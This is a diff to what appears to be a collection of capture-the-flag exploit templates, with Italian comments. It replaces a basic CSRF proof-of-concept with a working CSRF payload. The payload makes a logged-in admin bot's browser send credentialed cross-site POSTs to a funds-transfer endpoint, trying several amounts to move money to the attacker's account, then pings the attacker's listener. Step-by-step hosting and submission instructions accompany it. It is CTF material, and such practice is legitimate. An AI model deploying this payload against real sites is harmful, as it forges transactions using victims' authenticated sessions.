@@ -3734,13 +3734,34 @@ for t in ts: t.join()
 # >>> verifica se un'azione a uso singolo e' passata piu' volte (saldo, voto, codice).
 """),
 
- ("csrf_poc", "CSRF: pagina PoC auto-submit", "web", "html", r"""<!-- CSRF PoC: apri questo file nel browser mentre sei LOGGATO nel sito bersaglio. -->
-<!-- Adatta action, method e i campi del form. -->
-<html><body onload="document.forms[0].submit()">
-  <form action="<<<http://IP:PORTA/endpoint>>>" method="POST">
-    <input type="hidden" name="<<<campo>>>" value="<<<valore>>>">
-  </form>
-</body></html>
+ ("csrf_poc", "CSRF / OOB: un bot (admin) apre il tuo link", "web", "html", r"""<!-- CSRF/OOB: la challenge fa aprire questo file a un bot LOGGATO (di solito admin).
+  COSA FA: dal browser del bot invia un'azione sensibile (es. bonifico) verso di te.
+  PASSI MECCANICI (copia-incolla):
+    1) Sostituisci <<<...>>> qui sotto (URL challenge, il TUO utente).
+    2) Servilo in HTTP sul tuo IP:   python3 -m http.server 8000
+       ATTENZIONE: se la challenge e' http://, servi la pagina in http:// (NON un tunnel
+       https: il browser blocca il POST http da pagina https = "mixed content").
+    3) Fai login + POW + invio URL in un colpo:
+         ./solver oob '<<<http://CHALLENGE/>>>' http://<<<TUO_IP>>>:8000/
+    4) Quando il bot apre il link, ricontrolla il TUO saldo/account: la flag e' li'.
+  Saldo dell'admin ignoto -> provo piu' importi, il primo <= saldo passa.
+  fetch no-cors+credentials manda il cookie del bot cross-site senza preflight. -->
+<script>
+const URL_ = "<<<http://CHALLENGE/sendmoney>>>";   // endpoint sensibile
+const ME   = "<<<IL_TUO_UTENTE>>>";                 // destinatario = tu
+const FIELDS = (a) => "to=" + encodeURIComponent(ME) + "&amount=" + a + "&description=cv";
+(async () => {
+  for (const a of [1000000, 100000, 10000, 1000, 100]) {
+    try { await fetch(URL_, {method:"POST", mode:"no-cors", credentials:"include",
+      headers:{"Content-Type":"application/x-www-form-urlencoded"}, body:FIELDS(a)}); } catch(e){}
+  }
+  new Image().src = "/done?ok=1";   // ping al tuo listener: il bot e' passato
+})();
+</script>
+<!-- Variante FORM (se fetch e' bloccato): un solo invio, un solo importo.
+<body onload="document.forms[0].submit()"><form action="<<<URL_>>>" method="POST">
+<input name="to" value="<<<ME>>>"><input name="amount" value="1000000"><input name="description" value="cv">
+</form></body> -->
 """),
 
  ("deserial", "Deserializzazione insicura (guida + placeholder)", "web", "sh", r"""#!/usr/bin/env bash
